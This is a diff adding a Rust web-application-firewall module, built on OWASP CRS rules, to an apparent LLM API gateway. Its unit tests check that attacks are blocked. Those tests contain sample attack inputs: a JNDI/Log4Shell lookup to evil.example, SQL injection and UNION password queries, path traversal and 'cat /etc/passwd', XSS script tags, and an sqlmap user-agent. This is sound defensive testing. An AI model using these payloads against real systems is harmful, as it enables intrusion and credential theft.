@@ -1,0 +1,329 @@
+//! Embedded web application firewall: OWASP CRS rules evaluated by
+//! zentinel-modsec, a pure-Rust ModSecurity engine.
+//!
+//! Evaluation happens in two places:
+//! * request line and headers, before authentication (CRS early blocking),
+//!   for every public request;
+//! * the request body, after authentication, for completion requests — so
+//!   unauthenticated traffic cannot make the gateway parse large bodies.
+//!
+//! `detect` mode records what would have been blocked without blocking.
+
+use std::net::SocketAddr;
+use std::path::PathBuf;
+
+use anyhow::Context;
+use axum::http::HeaderMap;
+use serde::Deserialize;
+use zentinel_modsec::ModSecurity;
+
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq, Deserialize)]
+#[serde(rename_all = "snake_case")]
+pub enum WafMode {
+    Off,
+    /// Evaluate and record, never block.
+    #[default]
+    Detect,
+    Block,
+}
+
+impl WafMode {
+    pub fn as_str(self) -> &'static str {
+        match self {
+            WafMode::Off => "off",
+            WafMode::Detect => "detect",
+            WafMode::Block => "block",
+        }
+    }
+}
+
+#[derive(Clone, Debug, Deserialize)]
+#[serde(deny_unknown_fields)]
+pub struct WafConfig {
+    #[serde(default)]
+    pub mode: WafMode,
+    /// Rule files in load order (glob patterns allowed), e.g. engine
+    /// settings, crs-setup.conf, Fleet tuning, CRS rules.
+    pub rules: Vec<PathBuf>,
+}
+
+/// A request the rules would reject.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct Verdict {
+    pub status: u16,
+    /// Attack rules that matched (CRS bookkeeping rules omitted).
+    pub rules: Vec<String>,
+}
+
+pub struct Waf {
+    engine: ModSecurity,
+    pub mode: WafMode,
+}
+
+/// The request line and headers as seen on the wire.
+pub struct RequestHead<'a> {
+    pub method: &'a str,
+    /// Path and query, still percent-encoded.
+    pub uri: &'a str,
+    pub version: &'a str,
+    pub headers: &'a HeaderMap,
+    pub peer: SocketAddr,
+}
+
+/// Real detections are CRS rules 911100–944999 whose last three digits are
+/// at least 100; lower suffixes are paranoia-level markers.
+fn attack_rule(id: &str) -> bool {
+    id.parse::<u32>()
+        .is_ok_and(|n| (911_000..945_000).contains(&n) && n % 1000 >= 100)
+}
+
+impl Waf {
+    pub fn load(config: &WafConfig) -> anyhow::Result<Option<Self>> {
+        if config.mode == WafMode::Off {
+            return Ok(None);
+        }
+        let mut directives = String::new();
+        for path in &config.rules {
+            let text = path.to_str().context("rule paths must be UTF-8")?;
+            anyhow::ensure!(!text.contains('"'), "rule path contains a quote");
+            directives.push_str(&format!("Include \"{text}\"\n"));
+        }
+        let engine = ModSecurity::from_string(&directives)
+            .map_err(|e| anyhow::anyhow!("loading WAF rules: {e}"))?;
+        anyhow::ensure!(engine.rule_count() > 0, "WAF rule set is empty");
+        tracing::info!(
+            rules = engine.rule_count(),
+            mode = config.mode.as_str(),
+            "WAF loaded"
+        );
+        let waf = Self {
+            engine,
+            mode: config.mode,
+        };
+        waf.warm_up();
+        Ok(Some(waf))
+    }
+
+    /// Exercise the rule set once so lazily compiled patterns are ready
+    /// before real traffic arrives.
+    fn warm_up(&self) {
+        let mut headers = HeaderMap::new();
+        headers.insert("content-type", "application/json".parse().unwrap());
+        headers.insert("user-agent", "fleet-warmup".parse().unwrap());
+        let peer = "127.0.0.1:1".parse().unwrap();
+        for (uri, body) in [
+            ("/v1/models?warm=1", None),
+            (
+                "/v1/chat/completions",
+                Some(&br#"{"model":"m","messages":[{"role":"user","content":"x"}]}"#[..]),
+            ),
+            ("/v1/other", Some(&br#"{"q":"warm"}"#[..])),
+        ] {
+            let head = RequestHead {
+                method: "POST",
+                uri,
+                version: "HTTP/1.1",
+                headers: &headers,
+                peer,
+            };
+            let _ = match body {
+                Some(body) => self.check_body(&head, body),
+                None => self.check_head(&head),
+            };
+        }
+    }
+
+    fn transaction(
+        &self,
+        head: &RequestHead<'_>,
+    ) -> Result<zentinel_modsec::engine::Transaction, String> {
+        let mut tx = self.engine.new_transaction();
+        tx.set_client_addr(&head.peer.ip().to_string(), head.peer.port());
+        tx.process_uri(head.uri, head.method, head.version)
+            .map_err(|e| e.to_string())?;
+        for (name, value) in head.headers {
+            tx.add_request_header_bytes(name.as_str().as_bytes(), value.as_bytes())
+                .map_err(|e| e.to_string())?;
+        }
+        tx.process_request_headers().map_err(|e| e.to_string())?;
+        Ok(tx)
+    }
+
+    fn verdict(tx: &zentinel_modsec::engine::Transaction) -> Option<Verdict> {
+        tx.intervention().map(|i| Verdict {
+            status: if i.status >= 400 { i.status } else { 403 },
+            rules: tx
+                .matched_rules()
+                .iter()
+                .filter(|id| attack_rule(id))
+                .cloned()
+                .collect(),
+        })
+    }
+
+    /// Phase 1 only: request line and headers (a body follows later).
+    pub fn check_head(&self, head: &RequestHead<'_>) -> Option<Verdict> {
+        match self.transaction(head) {
+            Ok(tx) => Self::verdict(&tx),
+            Err(e) => {
+                tracing::warn!(error = %e, "WAF could not evaluate request headers");
+                None
+            }
+        }
+    }
+
+    /// Phases 1 and 2 with the complete request body.
+    pub fn check_body(&self, head: &RequestHead<'_>, body: &[u8]) -> Option<Verdict> {
+        let result = self.transaction(head).and_then(|mut tx| {
+            if let Some(v) = Self::verdict(&tx) {
+                return Ok(Some(v));
+            }
+            tx.append_request_body(body).map_err(|e| e.to_string())?;
+            tx.process_request_body().map_err(|e| e.to_string())?;
+            Ok(Self::verdict(&tx))
+        });
+        match result {
+            Ok(verdict) => verdict,
+            Err(e) => {
+                tracing::warn!(error = %e, "WAF could not evaluate request body");
+                None
+            }
+        }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn repo_root() -> PathBuf {
+        PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("../..")
+    }
+
+    pub fn test_waf() -> Waf {
+        let root = repo_root();
+        Waf::load(&WafConfig {
+            mode: WafMode::Block,
+            rules: vec![
+                root.join("deploy/gateway/waf/fleet-engine.conf"),
+                root.join("third_party/coreruleset/crs-setup.conf.example"),
+                root.join("deploy/gateway/waf/fleet-before-crs.conf"),
+                root.join("third_party/coreruleset/rules/*.conf"),
+            ],
+        })
+        .unwrap()
+        .unwrap()
+    }
+
+    fn head<'a>(method: &'a str, uri: &'a str, headers: &'a HeaderMap) -> RequestHead<'a> {
+        RequestHead {
+            method,
+            uri,
+            version: "HTTP/1.1",
+            headers,
+            peer: "203.0.113.7:5000".parse().unwrap(),
+        }
+    }
+
+    fn headers(pairs: &[(&'static str, &str)]) -> HeaderMap {
+        let mut h = HeaderMap::new();
+        h.insert("host", "fleet.example".parse().unwrap());
+        h.insert("accept", "*/*".parse().unwrap());
+        h.insert("user-agent", "OpenAI/Python 1.99".parse().unwrap());
+        for (k, v) in pairs {
+            h.insert(*k, v.parse().unwrap());
+        }
+        h
+    }
+
+    #[test]
+    fn prompts_with_code_are_allowed() {
+        let waf = test_waf();
+        let h = headers(&[("content-type", "application/json")]);
+        let body = br#"{"model":"m","messages":[{"role":"user","content":"Fix: SELECT * FROM users WHERE id=1 OR 1=1; <script>alert(1)</script>; cat /etc/passwd; ${jndi:ldap://x}"}]}"#;
+        assert_eq!(
+            waf.check_body(&head("POST", "/v1/chat/completions", &h), body),
+            None
+        );
+        assert_eq!(
+            waf.check_head(&head("GET", "/v1/models", &headers(&[]))),
+            None
+        );
+    }
+
+    #[test]
+    fn attacks_in_headers_and_uri_are_blocked() {
+        let waf = test_waf();
+        let cases = [
+            (
+                "GET",
+                "/v1/models?id=1%27%20OR%20%271%27=%271",
+                headers(&[]),
+            ),
+            ("GET", "/v1/models/../../etc/passwd", headers(&[])),
+            (
+                "GET",
+                "/v1/models",
+                headers(&[("user-agent", "${jndi:ldap://evil.example/a}")]),
+            ),
+            (
+                "GET",
+                "/v1/models",
+                headers(&[("user-agent", "sqlmap/1.7")]),
+            ),
+            (
+                "GET",
+                "/v1/models",
+                headers(&[("referer", "<script>alert(1)</script>")]),
+            ),
+            ("PUT", "/v1/models", headers(&[])),
+        ];
+        for (method, uri, h) in &cases {
+            let verdict = waf.check_body(&head(method, uri, h), b"");
+            assert!(verdict.is_some(), "not blocked: {method} {uri} {h:?}");
+        }
+    }
+
+    #[test]
+    fn phase_one_rules_block_before_the_body_arrives() {
+        let waf = test_waf();
+        let scanner = headers(&[
+            ("user-agent", "sqlmap/1.7"),
+            ("content-type", "application/json"),
+        ]);
+        assert!(
+            waf.check_head(&head("POST", "/v1/chat/completions", &scanner))
+                .is_some()
+        );
+        let form = headers(&[("content-type", "application/x-www-form-urlencoded")]);
+        assert!(
+            waf.check_head(&head("POST", "/v1/chat/completions", &form))
+                .is_some()
+        );
+        // Phase-2 header rules still apply once the body is evaluated.
+        let jndi = headers(&[
+            ("user-agent", "${jndi:ldap://evil.example/a}"),
+            ("content-type", "application/json"),
+        ]);
+        let body = br#"{"model":"m","messages":[{"role":"user","content":"hi"}]}"#;
+        assert!(
+            waf.check_body(&head("POST", "/v1/chat/completions", &jndi), body)
+                .is_some()
+        );
+    }
+
+    #[test]
+    fn injection_in_json_outside_prompts_is_blocked() {
+        let waf = test_waf();
+        let h = headers(&[("content-type", "application/json")]);
+        let verdict = waf.check_body(
+            &head("POST", "/v1/other", &h),
+            br#"{"q":"1' UNION SELECT password FROM users--"}"#,
+        );
+        let verdict = verdict.expect("blocked");
+        assert!(
+            verdict.rules.iter().any(|r| r.starts_with("942")),
+            "{verdict:?}"
+        );
+    }
+}
